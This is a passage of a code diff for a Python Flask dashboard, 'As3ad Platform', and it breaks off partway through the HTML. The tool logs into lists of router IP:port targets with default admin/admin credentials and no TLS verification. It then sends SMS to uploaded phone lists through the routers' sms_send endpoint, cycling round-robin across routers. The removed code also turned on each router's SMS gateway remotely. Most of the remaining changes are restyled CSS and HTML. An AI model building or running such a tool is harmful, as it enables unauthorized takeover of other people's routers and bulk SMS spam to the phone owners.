@@ -1,18 +1,18 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Tester (Marathon + Gentle Strategies + Load Balancing)
-Optimized for weak routers (TR1905) to prevent hangs and timeouts.
+As3ad Platform - Professional Admin Dashboard (Sequential Round-Robin)
+Sends exactly 1 SMS per router per round, cycling through routers and phones to prevent hangs.
 """
 
 import os
 import json
 import time
 import random
-import math
+import html
+import urllib.parse
 import threading
 from datetime import datetime
-from concurrent.futures import ThreadPoolExecutor, as_completed
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
 
 try:
@@ -43,27 +43,10 @@ DEFAULT_ROUTER_PASS = "admin"
 # ====================== Job state ======================
 job_lock = threading.Lock()
 current_job = {
-    "running": False,
-    "stop_requested": False,
-    "total": 0,
-    "done": 0,
-    "success": 0,
-    "failed": 0,
-    "current_target": "",
-    "started_at": None,
-    "messages_per_ip": 1,
-    "workers": 1,
-    "delay_min": 10,
-    "delay_max": 20,
-    "phones_per_batch": 4,
-    "batch_delay_min": 30,
-    "batch_delay_max": 45,
-    "deep_sleep_after": 5,
-    "deep_sleep_min": 180,
-    "deep_sleep_max": 240,
-    "distribute_phones": True,
-    "phones": [],
-    "mode": "number",
+    "running": False, "stop_requested": False,
+    "total": 0, "done": 0, "success": 0, "failed": 0,
+    "current_target": "", "started_at": None,
+    "rounds": 10, "delay_between_routers": 5, "delay_between_rounds": 10
 }
 
 # ====================== Helpers ======================
@@ -71,8 +54,7 @@ def load_json(path, default=None):
     if default is None: default = {}
     if os.path.exists(path):
         try:
-            with open(path, "r", encoding="utf-8") as f:
-                return json.load(f)
+            with open(path, "r", encoding="utf-8") as f: return json.load(f)
         except Exception: pass
     return default
 
@@ -106,20 +88,19 @@ def normalize_phone(phone):
     return phone or None
 
 def load_checked():
-    s = set()
+    s = {}
     for line in load_lines(CHECKED_FILE):
-        key = line.split("|")[0].strip()
-        n = normalize_target(key)
-        if n: s.add(n)
+        parts = line.split("|")
+        n = normalize_target(parts[0].strip())
+        if n:
+            s[n] = parts[1].strip() if len(parts) > 1 else "Processed"
     return s
 
-def load_success_count():
-    return len(load_lines(SUCCESS_FILE))
+def load_success_count(): return len(load_lines(SUCCESS_FILE))
 
 def append_operation(op):
     with open(OPERATIONS_FILE, "a", encoding="utf-8") as f:
-        f.write(json.dumps(op, ensure_ascii=False) + "\n")
-        f.flush()
+        f.write(json.dumps(op, ensure_ascii=False) + "\n"); f.flush()
         try: os.fsync(f.fileno())
         except Exception: pass
 
@@ -141,242 +122,132 @@ def router_login(session, host, port):
             base = f"{protocol}://{host}:{port}"
             url = f"{base}/cgi-bin/luci"
             data = {"luci_username": DEFAULT_ROUTER_USER, "luci_password": DEFAULT_ROUTER_PASS}
-            headers = {
-                "Content-Type": "application/x-www-form-urlencoded",
-                "Origin": base, "Referer": url,
-                "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36"
-            }
-            # Timeout = 45s (Gentle)
+            headers = {"Content-Type": "application/x-www-form-urlencoded", "Origin": base, "Referer": url}
             r = session.post(url, data=data, headers=headers, timeout=45, allow_redirects=False)
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
-                if "stok=" in loc:
-                    stok = loc.split("stok=")[1].split("/")[0].split(";")[0]
-                    return protocol, stok
-            if r.status_code == 200 and "stok=" in r.url:
-                stok = r.url.split("stok=")[1].split("/")[0]
-                return protocol, stok
-        except Exception:
-            continue
+                if "stok=" in loc: return protocol, loc.split("stok=")[1].split("/")[0].split(";")[0]
+            if r.status_code == 200 and "stok=" in r.url: return protocol, r.url.split("stok=")[1].split("/")[0]
+        except Exception: continue
     return None, None
-
-def enable_sms_gateway(session, protocol, host, port, stok):
-    base = f"{protocol}://{host}:{port}"
-    url = f"{base}/cgi-bin/luci/;stok={stok}/admin/services/sms/smsgateway"
-    headers = {"User-Agent": "Mozilla/5.0", "Origin": base, "Referer": url + "/"}
-    try: session.get(url + "/", headers=headers, timeout=45)
-    except Exception: pass
-    try:
-        files = {
-            "cbi.submit": (None, "1"), "cbi.cbe.sms.gateway.enabled": (None, "1"),
-            "cbid.sms.gateway.enabled": (None, "1"), "cbid.sms.gateway.username": (None, DEFAULT_SMS_USER),
-            "cbid.sms.gateway.password": (None, DEFAULT_SMS_PASS), "cbi.apply": (None, "Save & Apply")
-        }
-        r = session.post(url, files=files, headers=headers, timeout=45)
-        if r.status_code == 200: return True
-    except Exception: pass
-    return False
 
 def send_sms(session, protocol, host, port, phone, text):
     url = f"{protocol}://{host}:{port}/cgi-bin/sms_send"
-    params = {"username": DEFAULT_SMS_USER, "password": DEFAULT_SMS_PASS, "number": phone, "text": text}
+    clean_text = html.unescape(text)
+    encoded_text = urllib.parse.quote(clean_text)
+    full_url = f"{url}?username={DEFAULT_SMS_USER}&password={DEFAULT_SMS_PASS}&number={phone}&text={encoded_text}"
     try:
-        # Timeout = 45s (Gentle)
-        r = session.get(url, params=params, timeout=45)
+        r = session.get(full_url, timeout=45)
         return r.status_code == 200, (r.text or "")[:120]
     except Exception as e:
         return False, str(e)[:120]
 
-def check_router_alive(session, protocol, host, port):
-    try:
-        r = session.get(f"{protocol}://{host}:{port}/cgi-bin/luci", timeout=15)
-        return r.status_code == 200
-    except:
-        return False
-
-def process_one_target(target, seq_num, phones, messages_per_ip,
-                       delay_min, delay_max, texts_list,
-                       phones_per_batch, batch_delay_min, batch_delay_max,
-                       deep_sleep_after, deep_sleep_min, deep_sleep_max,
-                       stop_event):
-    full = normalize_target(target)
-    if not full: return full, False, "INVALID TARGET"
-    if not phones: return full, True, "NO PHONES ASSIGNED"
-
-    host, port = full.split(":")
-    session = requests.Session()
-    session.verify = False
-
-    protocol, stok = router_login(session, host, port)
-    if not stok: return full, False, "LOGIN FAIL"
-
-    if not enable_sms_gateway(session, protocol, host, port, stok):
-        time.sleep(5)
-        if not enable_sms_gateway(session, protocol, host, port, stok):
-            return full, False, "GATEWAY FAIL"
-
-    time.sleep(5) # Initial grace period
-
-    mode = "text" if texts_list else "number"
-    round_texts = []
-    for i in range(messages_per_ip):
-        if texts_list:
-            base_text = random.choice(texts_list)
-            round_texts.append(f"{base_text} ({i+1})" if messages_per_ip > 1 else base_text)
-        else:
-            round_texts.append(str(seq_num) if messages_per_ip == 1 else f"{seq_num}-{i+1}")
-
-    phones_per_batch = max(1, phones_per_batch)
-    batches = [phones[i:i+phones_per_batch] for i in range(0, len(phones), phones_per_batch)]
-    
-    total_success = 0
-    total_sends = 0
-
-    for i, text in enumerate(round_texts):
-        if stop_event.is_set(): break
-        for batch_idx, batch in enumerate(batches):
-            if stop_event.is_set(): break
-            
-            batch_results = []
-            for phone in batch:
-                if stop_event.is_set(): break
-                ok, err = send_sms(session, protocol, host, port, phone, text)
-                
-                # Cooling down logic
-                if not ok and ("timed out" in err or "Timeout" in err or "Connection" in err):
-                    with job_lock:
-                        current_job["current_target"] = f"{full} (Cooling down after timeout...)"
-                        save_json(JOB_STATUS_FILE, current_job)
-                    time.sleep(120)
-                    if not check_router_alive(session, protocol, host, port):
-                        time.sleep(60)
-                        
-                batch_results.append({
-                    "phone": phone, "text": text, "ok": bool(ok), "round": i + 1, "batch": batch_idx + 1,
-                })
-                # Micro-delay between numbers
-                time.sleep(5)
-                
-            # Log batch immediately
-            op = {
-                "ts": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-                "target": full, "seq": seq_num, "mode": mode,
-                "round": i + 1, "batch": batch_idx + 1, "total_batches": len(batches),
-                "results": batch_results,
-            }
-            append_operation(op)
-
-            with job_lock:
-                current_job["current_target"] = f"{full} (Batch {batch_idx+1}/{len(batches)})"
-                save_json(JOB_STATUS_FILE, current_job)
-
-            total_success += sum(1 for r in batch_results if r["ok"])
-            total_sends += len(batch_results)
-
-            # Delay between batches
-            if batch_idx < len(batches) - 1 and not stop_event.is_set():
-                time.sleep(random.uniform(batch_delay_min, batch_delay_max))
-                
-            # Deep Sleep
-            if deep_sleep_after > 0 and (batch_idx + 1) % deep_sleep_after == 0 and batch_idx < len(batches) - 1:
-                sleep_time = random.uniform(deep_sleep_min, deep_sleep_max)
-                with job_lock:
-                    current_job["current_target"] = f"{full} (Deep Sleep: {int(sleep_time)}s)"
-                    save_json(JOB_STATUS_FILE, current_job)
-                time.sleep(sleep_time)
-
-    if total_success > 0:
-        return full, True, f"SENT {total_success}/{total_sends} (id={seq_num})"
-    return full, False, "SMS FAIL"
-
 # ====================== Job Runner ======================
-def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
-            phones_per_batch, batch_delay_min, batch_delay_max,
-            deep_sleep_after, deep_sleep_min, deep_sleep_max,
-            distribute_phones, selected_targets=None):
+def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, selected_targets=None):
     global current_job
     texts_list = load_lines(TEXTS_FILE)
     stop_event = threading.Event()
     
+    phones_list = load_lines(PHONES_FILE)
+    
+    # 1. Prepare targets
+    all_targets = load_lines(TARGETS_FILE)
+    if selected_targets:
+        targets = [t for t in all_targets if t in selected_targets]
+    else:
+        targets = all_targets
+
+    total_messages = len(targets) * rounds
+    
     with job_lock:
         current_job.update({
-            "stop_requested": False, "running": True,
+            "running": True, "stop_requested": False,
             "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-            "phones": phones, "messages_per_ip": messages_per_ip, "workers": workers,
-            "delay_min": delay_min, "delay_max": delay_max,
-            "phones_per_batch": phones_per_batch, "batch_delay_min": batch_delay_min, "batch_delay_max": batch_delay_max,
-            "deep_sleep_after": deep_sleep_after, "deep_sleep_min": deep_sleep_min, "deep_sleep_max": deep_sleep_max,
-            "distribute_phones": distribute_phones,
-            "done": 0, "success": 0, "failed": 0, "mode": "text" if texts_list else "number",
+            "total": total_messages, "done": 0, "success": 0, "failed": 0,
+            "rounds": rounds, "delay_between_routers": delay_between_routers, 
+            "delay_between_rounds": delay_between_rounds, "current_target": ""
         })
-
-    all_targets = load_lines(TARGETS_FILE)
-    seq_map = {normalize_target(t): i + 1 for i, t in enumerate(all_targets) if normalize_target(t)}
-    already = load_checked()
-    selected_set = set(normalize_target(t) for t in selected_targets if t) if selected_targets else None
-
-    remaining = []
-    for t in all_targets:
-        key = normalize_target(t)
-        if not key or key in already: continue
-        if selected_set is not None and key not in selected_set: continue
-        remaining.append(t)
-
-    with job_lock:
-        current_job["total"] = len(remaining)
         save_json(JOB_STATUS_FILE, current_job)
-
-    if not remaining:
-        with job_lock:
-            current_job["running"] = False
-            save_json(JOB_STATUS_FILE, current_job)
+        
+    if not targets or not phones_list:
+        with job_lock: current_job["running"] = False; save_json(JOB_STATUS_FILE, current_job)
         return
 
-    # --- LOAD BALANCING LOGIC ---
-    target_phones_map = {}
-    if distribute_phones and len(remaining) > 0:
-        # Distribute equally
-        chunk_size = math.ceil(len(phones) / len(remaining))
-        for idx, t in enumerate(remaining):
-            start_idx = idx * chunk_size
-            target_phones_map[t] = phones[start_idx : start_idx + chunk_size]
-    else:
-        # Send to ALL phones for each router
-        for t in remaining:
-            target_phones_map[t] = phones
-    # ----------------------------
-
-    def worker_wrapper(target):
-        if current_job.get("stop_requested"): return None
-        key = normalize_target(target)
-        assigned_phones = target_phones_map.get(target, [])
-        return process_one_target(
-            target, seq_map.get(key, 0), assigned_phones, messages_per_ip, delay_min, delay_max, texts_list,
-            phones_per_batch, batch_delay_min, batch_delay_max,
-            deep_sleep_after, deep_sleep_min, deep_sleep_max, stop_event
-        )
-
+    # 2. Login to all routers ONCE and keep sessions alive
+    router_sessions = {}
+    for t in targets:
+        full = normalize_target(t)
+        host, port = full.split(":")
+        sess = requests.Session(); sess.verify = False
+        proto, stok = router_login(sess, host, port)
+        if stok:
+            router_sessions[t] = {"session": sess, "protocol": proto, "stok": stok, "host": host, "port": port, "alive": True}
+        else:
+            router_sessions[t] = {"alive": False} # Failed to login initially
+            
+    phone_idx = 0
+    
+    # 3. Start the Round-Robin Loop
     try:
-        with ThreadPoolExecutor(max_workers=workers) as executor:
-            futures = {executor.submit(worker_wrapper, t): t for t in remaining}
-            for future in as_completed(futures):
-                if current_job.get("stop_requested"):
-                    stop_event.set()
-                    break
-                result = future.result()
-                if result is None: continue
-                target, ok, msg = result
-                append_line(CHECKED_FILE, target)
+        for rnd in range(1, rounds + 1):
+            if stop_event.is_set(): break
+            
+            for i, t in enumerate(targets):
+                if stop_event.is_set(): break
+                
+                rd = router_sessions[t]
+                if not rd["alive"]: continue # Skip dead routers
+                
+                # Get next phone number (cycle if we reach the end)
+                phone = phones_list[phone_idx % len(phones_list)]
+                phone_idx += 1
+                
+                # Get text
+                text = random.choice(texts_list) if texts_list else f"{i+1}-{rnd}"
+                
+                with job_lock:
+                    current_job["current_target"] = f"{t} (Round {rnd}/{rounds})"
+                    save_json(JOB_STATUS_FILE, current_job)
+                
+                # Send SMS
+                ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
+                
+                # If failed, try to re-login once (maybe session expired)
+                if not ok:
+                    proto, stok = router_login(rd["session"], rd["host"], rd["port"])
+                    if stok:
+                        rd["protocol"] = proto
+                        rd["stok"] = stok
+                        ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
+                    
+                    if not ok:
+                        rd["alive"] = False # Mark as dead for the rest of the job
+                
+                # Log result
+                op = {
+                    "ts": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+                    "target": t, "seq": i+1, "round": rnd,
+                    "phone": phone, "text": text, "ok": bool(ok), "err": err
+                }
+                append_operation(op)
+                
                 with job_lock:
                     current_job["done"] += 1
-                    if ok:
-                        current_job["success"] += 1
-                        append_line(SUCCESS_FILE, f"{target} | {msg}")
-                    else:
-                        current_job["failed"] += 1
+                    if ok: current_job["success"] += 1
+                    else: current_job["failed"] += 1
                     save_json(JOB_STATUS_FILE, current_job)
-    except Exception as e:
-        with job_lock: current_job["current_target"] = f"ERROR: {e}"
+                
+                # Delay between routers
+                if i < len(targets) - 1:
+                    time.sleep(delay_between_routers)
+                    
+            # Delay between rounds
+            if rnd < rounds:
+                with job_lock:
+                    current_job["current_target"] = f"Round {rnd} finished. Waiting for {delay_between_rounds}s..."
+                    save_json(JOB_STATUS_FILE, current_job)
+                time.sleep(delay_between_rounds)
+                
     finally:
         with job_lock:
             current_job["running"] = False
@@ -390,35 +261,33 @@ LOGIN_HTML = """
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>As3ad | Login</title>
-<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+<title>As3ad Admin | Login</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-:root{--bg:#050810;--panel:rgba(15,23,42,.85);--primary:#00f0ff;--text:#e2e8f0;--muted:#64748b;--danger:#f43f5e;--border:rgba(0,240,255,.2)}
-*{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
-body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh;background-image:radial-gradient(circle at 10% 20%,rgba(0,240,255,.12) 0%,transparent 40%),radial-gradient(circle at 90% 80%,rgba(16,185,129,.08) 0%,transparent 40%)}
-.box{background:var(--panel);backdrop-filter:blur(20px);padding:45px 35px;border-radius:22px;box-shadow:0 25px 50px rgba(0,0,0,.5),inset 0 0 0 1px var(--border);width:100%;max-width:400px;text-align:center}
-.logo{font-size:42px;margin-bottom:12px;filter:drop-shadow(0 0 10px var(--primary))}
-h2{font-weight:900;font-size:26px;margin-bottom:6px}
-.sub{color:var(--muted);margin-bottom:28px;font-size:14px;font-weight:600}
-.ig{margin-bottom:16px;text-align:left}
-label{display:block;margin-bottom:6px;font-size:13px;color:#94a3b8;font-weight:700}
-input{width:100%;padding:14px;background:rgba(0,0,0,.3);border:1px solid #334155;border-radius:11px;color:#fff;outline:none;font-size:15px}
-input:focus{border-color:var(--primary);box-shadow:0 0 12px rgba(0,240,255,.2)}
-button{width:100%;padding:15px;background:var(--primary);color:#000;border:none;border-radius:11px;font-size:16px;font-weight:900;cursor:pointer;margin-top:8px}
-button:hover{opacity:.9;transform:translateY(-1px)}
-.err{color:var(--danger);background:rgba(244,63,94,.1);padding:10px;border-radius:8px;margin-bottom:16px;font-size:13px;border:1px solid rgba(244,63,94,.3)}
+:root{--bg:#f8fafc;--card:#ffffff;--primary:#2563eb;--primary-hover:#1d4ed8;--text:#1e293b;--muted:#64748b;--border:#e2e8f0;--danger:#ef4444}
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Inter',sans-serif}
+body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh}
+.box{background:var(--card);padding:40px;border-radius:12px;box-shadow:0 4px 6px -1px rgba(0,0,0,0.1),0 2px 4px -1px rgba(0,0,0,0.06);width:100%;max-width:400px;border:1px solid var(--border)}
+.logo{font-size:24px;font-weight:700;color:var(--primary);margin-bottom:8px;text-align:center}
+.sub{color:var(--muted);margin-bottom:28px;font-size:14px;text-align:center}
+.ig{margin-bottom:20px;text-align:left}
+label{display:block;margin-bottom:6px;font-size:13px;font-weight:600;color:var(--text)}
+input{width:100%;padding:10px 14px;background:#fff;border:1px solid var(--border);border-radius:8px;color:var(--text);outline:none;font-size:14px;transition:border .2s}
+input:focus{border-color:var(--primary);box-shadow:0 0 0 3px rgba(37,99,235,0.1)}
+button{width:100%;padding:12px;background:var(--primary);color:#fff;border:none;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer;transition:background .2s}
+button:hover{background:var(--primary-hover)}
+.err{color:var(--danger);background:#fef2f2;padding:10px;border-radius:8px;margin-bottom:16px;font-size:13px;border:1px solid #fecaca;text-align:center}
 </style>
 </head>
 <body>
 <div class="box">
-<div class="logo">⚡</div>
-<h2>As3ad Platform</h2>
-<p class="sub">Router SMS Tester</p>
+<div class="logo">As3ad Admin</div>
+<div class="sub">Sign in to manage your routers</div>
 {% if error %}<div class="err">{{ error }}</div>{% endif %}
 <form method="POST">
 <div class="ig"><label>Username</label><input type="text" name="username" required autocomplete="off"></div>
 <div class="ig"><label>Password</label><input type="password" name="password" required></div>
-<button type="submit">Login</button>
+<button type="submit">Sign In</button>
 </form>
 </div>
 </body>
@@ -431,110 +300,109 @@ DASHBOARD_HTML = """
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>As3ad | Router Tester</title>
-<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+<title>As3ad Admin | Dashboard</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-:root{--bg:#050810;--panel:#0f172a;--primary:#00f0ff;--success:#10b981;--danger:#f43f5e;--warning:#f59e0b;--text:#e2e8f0;--muted:#64748b;--border:#1e293b}
-*{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
+:root{--bg:#f8fafc;--card:#ffffff;--primary:#2563eb;--primary-hover:#1d4ed8;--text:#1e293b;--muted:#64748b;--border:#e2e8f0;--success:#10b981;--danger:#ef4444;--warning:#f59e0b}
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Inter',sans-serif}
 body{background:var(--bg);color:var(--text);min-height:100vh}
-.top{background:var(--panel);border-bottom:1px solid var(--border);padding:16px 24px;display:flex;justify-content:space-between;align-items:center}
-.brand{font-size:22px;font-weight:900;display:flex;align-items:center;gap:8px}
-.brand span{color:var(--primary);filter:drop-shadow(0 0 6px var(--primary))}
-.nav-links{display:flex;gap:18px;align-items:center}
-.nav-links a{text-decoration:none;font-weight:700;font-size:14px}
-.nav-links .logs-link{color:var(--primary)}
-.nav-links .logout{color:var(--danger)}
-.wrap{max-width:960px;margin:0 auto;padding:28px 18px}
-h1{font-size:24px;font-weight:900;margin-bottom:22px}
-.card{background:var(--panel);border:1px solid var(--border);border-radius:16px;padding:24px;margin-bottom:20px}
-.card-title{font-size:17px;font-weight:800;margin-bottom:18px;padding-bottom:12px;border-bottom:1px solid var(--border)}
+.top{background:var(--card);border-bottom:1px solid var(--border);padding:0 24px;height:64px;display:flex;justify-content:space-between;align-items:center;position:sticky;top:0;z-index:100}
+.brand{font-size:18px;font-weight:700;color:var(--primary)}
+.nav-links{display:flex;gap:24px;align-items:center}
+.nav-links a{text-decoration:none;font-weight:500;font-size:14px;color:var(--muted);transition:color .2s}
+.nav-links a:hover{color:var(--primary)}
+.nav-links a.active{color:var(--primary);font-weight:600}
+.wrap{max-width:1100px;margin:0 auto;padding:32px 24px}
+h1{font-size:24px;font-weight:700;margin-bottom:24px;color:var(--text)}
+.card{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:24px;margin-bottom:24px;box-shadow:0 1px 3px rgba(0,0,0,0.05)}
+.card-title{font-size:16px;font-weight:600;margin-bottom:20px;color:var(--text)}
 .fg{margin-bottom:16px}
-label{display:block;margin-bottom:7px;font-size:13px;color:var(--muted);font-weight:700}
-input,select,textarea{width:100%;padding:12px;background:rgba(0,0,0,.3);border:1px solid #334155;border-radius:10px;color:#fff;outline:none;font-size:14px}
-input:focus,select:focus,textarea:focus{border-color:var(--primary)}
-textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-family:monospace}
-.row{display:grid;grid-template-columns:1fr 1fr;gap:14px}
-.btn{padding:13px 18px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:14px;display:inline-flex;align-items:center;gap:8px;transition:.2s}
-.btn-p{background:var(--primary);color:#000}
-.btn-s{background:var(--success);color:#fff}
+label{display:block;margin-bottom:6px;font-size:13px;font-weight:600;color:var(--text)}
+input,select,textarea{width:100%;padding:10px 14px;background:#fff;border:1px solid var(--border);border-radius:8px;color:var(--text);outline:none;font-size:14px;transition:border .2s}
+input:focus,select:focus,textarea:focus{border-color:var(--primary);box-shadow:0 0 0 3px rgba(37,99,235,0.1)}
+textarea{resize:vertical;min-height:100px;font-family:monospace}
+.row{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+.btn{padding:10px 16px;border:none;border-radius:8px;font-weight:600;font-size:14px;cursor:pointer;transition:all .2s;display:inline-flex;align-items:center;gap:6px}
+.btn-p{background:var(--primary);color:#fff}
+.btn-p:hover{background:var(--primary-hover)}
 .btn-d{background:var(--danger);color:#fff}
-.btn-w{background:var(--warning);color:#000}
-.btn-sm{padding:8px 12px;font-size:12px}
-.btn:disabled{opacity:.45;cursor:not-allowed}
-.btns{display:flex;flex-wrap:wrap;gap:10px;margin-top:12px}
-.stat{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:18px}
-.stat-box{background:rgba(0,0,0,.35);border:1px solid var(--border);border-radius:12px;padding:14px;text-align:center}
-.stat-box .n{font-size:22px;font-weight:900;color:var(--primary)}
-.stat-box .l{font-size:12px;color:var(--muted);margin-top:4px}
-.info{background:rgba(0,240,255,.05);border:1px solid rgba(0,240,255,.18);border-radius:10px;padding:14px;font-size:13px;line-height:1.7;margin-bottom:16px}
-.info a{color:var(--primary)}
-.ok{color:var(--success)}.fail{color:var(--danger)}
-.progress-bar{height:8px;background:#1e293b;border-radius:4px;overflow:hidden;margin:12px 0}
-.progress-bar div{height:100%;background:var(--primary);transition:width .3s}
-.targets-list{max-height:380px;overflow-y:auto;background:rgba(0,0,0,.25);border:1px solid var(--border);border-radius:10px;padding:10px;margin-top:10px}
-.target-item{display:flex;align-items:center;gap:10px;padding:8px 10px;border-radius:8px;font-family:monospace;font-size:13px;color:#cbd5e1;cursor:pointer}
-.target-item:hover{background:rgba(0,240,255,.05)}
-.target-item input[type=checkbox]{width:auto;margin:0;cursor:pointer;transform:scale(1.15)}
-.target-item .seq{color:var(--primary);font-weight:900;min-width:44px}
-.targets-toolbar{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin-top:10px;font-size:13px;color:var(--muted)}
-.targets-toolbar .count{color:var(--primary);font-weight:700}
-.phones-count{font-size:12px;color:var(--muted);margin-top:6px}
-.phones-count b{color:var(--primary)}
-.batch-hint{background:rgba(245,158,11,.08);border:1px solid rgba(245,158,11,.3);border-radius:10px;padding:12px;font-size:13px;line-height:1.7;margin-top:8px}
-.batch-hint b{color:var(--warning)}
-.toggle-box{display:flex; align-items:flex-start; gap:12px; background:rgba(16,185,129,.1); border:1px solid rgba(16,185,129,.3); padding:14px; border-radius:10px; margin-bottom:16px;}
-.toggle-box input[type=checkbox]{width:22px; height:22px; margin-top:2px; cursor:pointer; accent-color: var(--success);}
-.toggle-box label{color:var(--text); font-size:14px; cursor:pointer; margin:0;}
-.toggle-box .desc{color:var(--muted); font-size:12px; font-weight:normal; margin-top:2px;}
-@media(max-width:700px){.row,.stat{grid-template-columns:1fr 1fr}.stat{grid-template-columns:1fr 1fr}}
+.btn-w{background:var(--warning);color:#fff}
+.btn-outline{background:#fff;border:1px solid var(--border);color:var(--text)}
+.btn-outline:hover{background:var(--bg)}
+.btn-sm{padding:6px 12px;font-size:12px}
+.btn:disabled{opacity:.6;cursor:not-allowed}
+.btns{display:flex;flex-wrap:wrap;gap:12px;margin-top:16px}
+.stat{display:grid;grid-template-columns:repeat(4,1fr);gap:16px;margin-bottom:24px}
+.stat-box{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:20px;box-shadow:0 1px 3px rgba(0,0,0,0.05)}
+.stat-box .n{font-size:28px;font-weight:700;color:var(--text)}
+.stat-box .l{font-size:13px;color:var(--muted);margin-top:4px;font-weight:500}
+.stat-box.ok .n{color:var(--success)}
+.stat-box.fail .n{color:var(--danger)}
+.info{background:#eff6ff;border:1px solid #bfdbfe;color:#1e40af;border-radius:8px;padding:16px;font-size:14px;margin-bottom:24px;line-height:1.5}
+.info a{color:var(--primary);font-weight:600;text-decoration:none}
+.progress-bar{height:8px;background:var(--border);border-radius:4px;overflow:hidden;margin-bottom:16px}
+.progress-bar div{height:100%;background:var(--primary);transition:width .3s ease}
+.targets-list{max-height:400px;overflow-y:auto;border:1px solid var(--border);border-radius:8px;margin-top:12px;background:#f8fafc}
+.target-item{display:flex;align-items:center;gap:12px;padding:12px 16px;border-bottom:1px solid var(--border);font-size:14px;cursor:pointer;transition:background .2s}
+.target-item:last-child{border-bottom:none}
+.target-item:hover{background:#fff}
+.target-item input[type=checkbox]{width:18px;height:18px;margin:0;cursor:pointer;accent-color:var(--primary)}
+.target-item .seq{color:var(--muted);font-weight:600;min-width:30px}
+.target-item .address{font-family:monospace;font-size:13px;font-weight:500;flex:1}
+.target-item .status-badge{font-size:11px;padding:4px 8px;border-radius:12px;font-weight:600}
+.sb-ok{background:#d1fae5;color:#065f46}
+.sb-fail{background:#fee2e2;color:#991b1b}
+.sb-warn{background:#fef3c7;color:#92400e}
+.sb-none{background:#f1f5f9;color:#475569}
+.targets-toolbar{display:flex;gap:12px;align-items:center;flex-wrap:wrap;margin-top:16px;font-size:13px;color:var(--muted)}
+.targets-toolbar .count{color:var(--primary);font-weight:600}
+.batch-hint{background:#fffbeb;border:1px solid #fde68a;border-radius:8px;padding:16px;font-size:13px;line-height:1.6;color:#92400e;margin-top:16px}
+@media(max-width:768px){.row,.stat{grid-template-columns:1fr}.top{padding:0 16px}.wrap{padding:20px 16px}}
 </style>
 </head>
 <body>
 <div class="top">
-  <div class="brand"><span>⚡</span> As3ad Router Tester</div>
+  <div class="brand">As3ad Admin</div>
   <div class="nav-links">
-    <a href="/logs" class="logs-link">📋 Operations Log</a>
-    <a href="/logout" class="logout">Logout</a>
+    <a href="/" class="active">Dashboard</a>
+    <a href="/logs">Operations Log</a>
+    <a href="/logout" style="color:var(--danger)">Logout</a>
   </div>
 </div>
 
 <div class="wrap">
-  <h1>Router SMS Tester</h1>
-
-  <div class="info">
-    Each router sends a numbered SMS (or a custom text) to <b>every</b> phone in your list.
-    Open the <a href="/logs">Operations Log</a> to see exactly what was sent.
-  </div>
+  <h1>Dashboard</h1>
 
   <div class="stat">
-    <div class="stat-box"><div class="n" id="sTotal">0</div><div class="l">Remaining</div></div>
+    <div class="stat-box"><div class="n" id="sTotal">0</div><div class="l">Total Messages</div></div>
     <div class="stat-box"><div class="n" id="sDone">0</div><div class="l">Processed</div></div>
-    <div class="stat-box"><div class="n ok" id="sSuccess">0</div><div class="l">Success</div></div>
-    <div class="stat-box"><div class="n fail" id="sFailed">0</div><div class="l">Failed</div></div>
+    <div class="stat-box ok"><div class="n" id="sSuccess">0</div><div class="l">Success</div></div>
+    <div class="stat-box fail"><div class="n" id="sFailed">0</div><div class="l">Failed</div></div>
   </div>
+  
   <div class="progress-bar"><div id="prog" style="width:0%"></div></div>
   <div class="info" id="statusLine">Status: Idle</div>
 
   <!-- 1. Targets -->
   <div class="card">
-    <div class="card-title">1) Target Addresses (IP:Port)</div>
+    <div class="card-title">1) Target Routers</div>
     <div class="fg">
       <label>Upload .txt file (one ip:port per line)</label>
       <input type="file" id="targetsFile" accept=".txt">
     </div>
     <div class="fg">
       <label>Or paste addresses here</label>
-      <textarea id="targetsPaste" placeholder="192.168.1.1:443&#10;10.0.0.5:8443"></textarea>
+      <textarea id="targetsPaste" placeholder="192.168.1.1:443&#10;10.0.0.5:8443" style="min-height:80px"></textarea>
     </div>
-    <button class="btn btn-p" onclick="saveTargets()">💾 Save Targets</button>
+    <button class="btn btn-outline" onclick="saveTargets()">Save Targets</button>
     <span id="targetsInfo" style="margin-left:12px;font-size:13px;color:var(--muted)"></span>
 
     <div class="targets-toolbar" id="targetsToolbar" style="display:none">
-      <button class="btn btn-p btn-sm" onclick="selectAll(true)">✓ Select All</button>
-      <button class="btn btn-w btn-sm" onclick="selectAll(false)">✗ Deselect All</button>
